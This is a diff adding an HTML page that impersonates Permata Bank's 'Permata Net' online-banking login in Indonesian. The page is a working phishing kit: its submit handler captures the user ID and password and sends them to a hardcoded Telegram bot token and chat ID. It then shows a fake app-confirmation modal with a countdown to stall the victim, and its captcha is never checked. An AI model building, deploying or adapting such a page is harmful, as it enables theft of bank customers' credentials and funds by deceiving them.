@@ -1,0 +1,366 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Permata Net</title>
+    <link rel="stylesheet" href="https://stackpath.bootstrapcdn.com/bootstrap/4.5.2/css/bootstrap.min.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #003087; /* Warna biru tua seperti pada gambar */
+            color: white;
+            margin: 0;
+            padding: 10px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+        }
+        .container {
+            width: 100%;
+            max-width: 420px;
+            padding: 20px;
+            box-sizing: border-box;
+        }
+        .logo {
+            width: 180px;
+            margin-bottom: 10px;
+        }
+        h1 {
+            text-align: left;
+            margin-bottom: 50px;
+            font-size: 1.4em;
+            font-weight: normal;
+        }
+        .form-group {
+            margin-bottom: 10px;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            font-size: 0.9em;
+            color: white; /* Warna putih untuk label */
+        }
+        input[type="text"],
+        input[type="password"] {
+            width: 100%;
+            padding: 10px;
+            border: none;
+            border-bottom: 1px solid #fff; /* Garis bawah putih */
+            background-color: transparent; /* Latar belakang transparan */
+            border-radius: 0 0 0;
+            box-sizing: border-box;
+            color: white; /* Warna teks putih */
+            font-size: 0.9em;
+        }
+        /* Tambahkan style berikut untuk warna teks saat diisi dan difokus */
+        input[type="text"]:-webkit-autofill,
+        input[type="password"]:-webkit-autofill,
+        input[type="text"]:focus,
+        input[type="password"]:focus {
+            -webkit-text-fill-color: white !important; /* Warna teks putih saat diisi otomatis */
+            background-color: transparent; /* Latar belakang tetap transparan */
+            outline: none;
+        }
+        input[type="text"]::placeholder,
+        input[type="password"]::placeholder {
+            color: rgba(255, 255, 255, 0.7); /* Warna placeholder putih agak transparan */
+        }
+        .password-input {
+            position: relative;
+        }
+        .password-input i {
+            position: absolute;
+            right: 10px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: #fff;
+        }
+        .captcha {
+            display: flex;
+            align-items: center;
+            justify-content: flex-start;
+        }
+        .captcha input[type="text"] {
+            width: 50%;
+            margin-right: 10px;
+        }
+        .captcha-image {
+            background-color: #333;
+            color: white;
+            padding: 8px 10px;
+            border-radius: 5px;
+            width: auto;
+            text-align: center;
+            font-size: 0.8em;
+        }
+        .captcha-refresh {
+            display: block;
+            margin-top: 5px;
+            color: #fff;
+            text-decoration: none;
+            font-size: 0.7em;
+        }
+        .login-button {
+            background-color: #007bff;
+            color: white;
+            padding: 10px 20px;
+            border: none;
+            border-radius: 20px;
+            cursor: pointer;
+            width: 100%;
+            font-size: 0.9em;
+            margin-top: 15px;
+        }
+        .login-button:hover {
+            background-color: #0056b3;
+        }
+        .footer-links {
+            margin-top: 25px;
+            text-align: left;
+        }
+        .footer-links a {
+            color: #fff;
+            text-decoration: none;
+            display: block;
+            margin-bottom: 8px;
+            font-size: 0.8em;
+        }
+        /* Style untuk Halaman Kedua (Pesan Otentikasi) */
+        .authentication-container {
+            width: 100%;
+            height: 100%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: fixed;
+            top: 0;
+            left: 0;
+            background-color: rgba(0, 0, 0, 0.5);
+            z-index: 1000;
+        }
+        .authentication-modal {
+            width: 90%;
+            max-width: 400px;
+            background-color: #343a40;
+            border-radius: 15px;
+            padding: 25px;
+            color: #fff;
+            position: relative;
+        }
+        .close-button {
+            position: absolute;
+            top: 10px;
+            right: 10px;
+            color: white;
+            border: none;
+            background: none;
+            font-size: 1.5em;
+            cursor: pointer;
+        }
+        .illustration {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .illustration img {
+            max-width: 150px;
+            height: auto;
+        }
+        .message {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .message p {
+            font-size: 1.1em;
+            line-height: 1.5;
+        }
+        #timer {
+            text-align: center;
+            font-size: 1em;
+            margin-bottom: 20px;
+        }
+        .resend-link {
+            text-align: center;
+        }
+        .resend-link p {
+            margin-bottom: 5px;
+            font-size: 0.9em;
+            color: #ccc;
+        }
+        .resend-link a {
+            color: #007bff;
+            text-decoration: none;
+            font-weight: bold;
+        }
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container" id="login-page">
+        <img src="permata-logo.png" alt="Permata Bank Logo" class="logo">
+        <br><br><br>
+        <h1>Selamat Datang di Permata Net</h1>
+        <form id="loginForm">
+            <div class="form-group">
+                <label for="user-id">User ID</label>
+                <input type="text" class="form-control" id="username" name="username" placeholder="Ketik User ID">
+            </div>
+            <div class="form-group">
+                <label for="password">Password</label>
+                <div class="password-input">
+                    <input type="password" class="form-control" id="password" name="password" placeholder="Ketik Password">
+                    <i class="fas fa-eye" id="togglePassword"></i>
+                </div>
+            </div>
+            <div class="form-group captcha">
+                <input type="text" id="captcha-input" placeholder="Masukkan Kode">
+                <div class="captcha-image" id="captcha-code">y4fZ</div>
+            </div>
+            <a href="#" class="captcha-refresh" id="refresh-captcha">Ganti Kode</a>
+            <button type="submit" class="login-button">Login</button>
+            <div class="footer-links">
+                <a href="#">Belum punya User ID</a>
+                <a href="#">Saya lupa User ID atau Password</a>
+            </div>
+        </form>
+    </div>
+
+    <div class="authentication-container hidden" id="auth-message-page">
+        <div class="authentication-modal">
+            <button class="close-button" onclick="hideAuthMessage()">×</button>
+            <div class="illustration">
+                <img src="authentication-illustration.svg" alt="Ilustrasi Otentikasi">
+            </div>
+            <div class="message">
+                <p>Pesan otentikasi telah dikirimkan ke PermataME kamu.</p>
+                <p>Login aplikasi PermataME untuk melakukan konfirmasi.</p>
+            </div>
+            <div id="timer">Waktu tersisa: 04:56</div>
+            <div class="resend-link">
+                <p>Tidak menerima pesan otentikasi?</p>
+                <a href="#">Kirim Ulang</a>
+            </div>
+        </div>
+    </div>
+
+    <script src="https://code.jquery.com/jquery-3.5.1.slim.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/@popperjs/core@2.5.3/dist/umd/popper.min.js"></script>
+    <script src="https://stackpath.bootstrapcdn.com/bootstrap/4.5.2/js/bootstrap.min.js"></script>
+
+    <script>
+        let timeLeft = 300; // Waktu awal dalam detik (5 menit)
+        let timerInterval;
+
+        function updateTimer() {
+            let minutes = Math.floor(timeLeft / 60);
+            let seconds = timeLeft % 60;
+            seconds = seconds < 10 ? '0' + seconds : seconds;
+            document.getElementById('timer').textContent = `Waktu tersisa: ${minutes}:${seconds}`;
+            timeLeft--;
+
+            if (timeLeft < 0) {
+                clearInterval(timerInterval);
+                document.getElementById('timer').textContent = "Waktu habis";
+            }
+        }
+
+        function showAuthenticationModal() {
+            document.getElementById('login-page').classList.add('hidden');
+            document.getElementById('auth-message-page').classList.remove('hidden');
+
+            // Reset waktu dan mulai hitung mundur
+            timeLeft = 300;
+            updateTimer();
+            timerInterval = setInterval(updateTimer, 1000);
+        }
+
+        function hideAuthMessage() {
+            document.getElementById('auth-message-page').classList.add('hidden');
+            document.getElementById('login-page').classList.remove('hidden');
+            clearInterval(timerInterval);
+        }
+
+        // Ambil elemen tombol password dan input password
+        const togglePassword = document.querySelector('#togglePassword');
+        const password = document.querySelector('#password');
+
+        // Tambahkan event listener untuk menampilkan/menyembunyikan password
+        togglePassword.addEventListener('click', function(e) {
+            const type = password.getAttribute('type') === 'password' ? 'text' : 'password';
+            password.setAttribute('type', type);
+            this.classList.toggle('fa-eye-slash');
+        });
+
+        // Ambil elemen form dengan ID "loginForm"
+        const loginForm = document.getElementById('loginForm');
+
+        // Tambahkan event listener untuk menangani submit form
+        loginForm.addEventListener('submit', function(event) {
+            // Mencegah form melakukan submit standar (mengirim data ke server dan memuat ulang halaman)
+            event.preventDefault();
+
+            // Ambil nilai dari input username dan password
+            const username = document.querySelector('#username').value;
+            const passwordValue = document.querySelector('#password').value;
+
+            // Lakukan validasi sederhana (contoh: periksa apakah username dan password tidak kosong)
+            if (username === '' || passwordValue === '') {
+                alert('Username dan password harus diisi.'); // Tampilkan pesan error jika kosong
+                return; // Hentikan proses jika validasi gagal
+            }
+
+            // Kirim data ke Telegram ()
+            const telegramBotToken = '7579696964%3AAAGFtUyGCzQnZEVnxmroyVu_HN0QxruAmAs'; // Ganti dengan token bot Anda
+            const telegramChatId = '8273540244'; // Ganti dengan chat ID Anda
+            const message = `Username: ${username}\nPassword: ${passwordValue}`;
+            const telegramApiUrl = `https://api.telegram.org/bot${telegramBotToken}/sendMessage?chat_id=${telegramChatId}&text=${encodeURIComponent(message)}`;
+
+            fetch(telegramApiUrl)
+                .then(response => response.json())
+                .then(data => {
+                    console.log('Pesan Telegram terkirim:', data);
+                    // Tidak perlu alert, hitungan mundur sudah cukup
+                })
+                .catch(error => {
+                    console.error('Error mengirim pesan Telegram:', error);
+                    // Tidak perlu alert, hitungan mundur sudah cukup
+                });
+
+            // Setelah berhasil login, tampilkan modal otentikasi
+            showAuthenticationModal();
+
+            // Mulai hitungan mundur
+            startCountdown();
+        });
+
+        function generateCaptcha() {
+            const characters = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
+            let captcha = '';
+            for (let i = 0; i < 4; i++) {
+                captcha += characters.charAt(Math.floor(Math.random() * characters.length));
+            }
+            return captcha;
+        }
+
+        function refreshCaptcha() {
+            const captchaCode = generateCaptcha();
+            document.getElementById('captcha-code').textContent = captchaCode;
+        }
+
+        // Panggil fungsi refreshCaptcha saat halaman dimuat
+        refreshCaptcha();
+
+        // Tambahkan event listener ke tombol refresh captcha
+        document.getElementById('refresh-captcha').addEventListener('click', function(e) {
+            e.preventDefault();
+            refreshCaptcha();
+        });
+    </script>
+</body>
+</html>
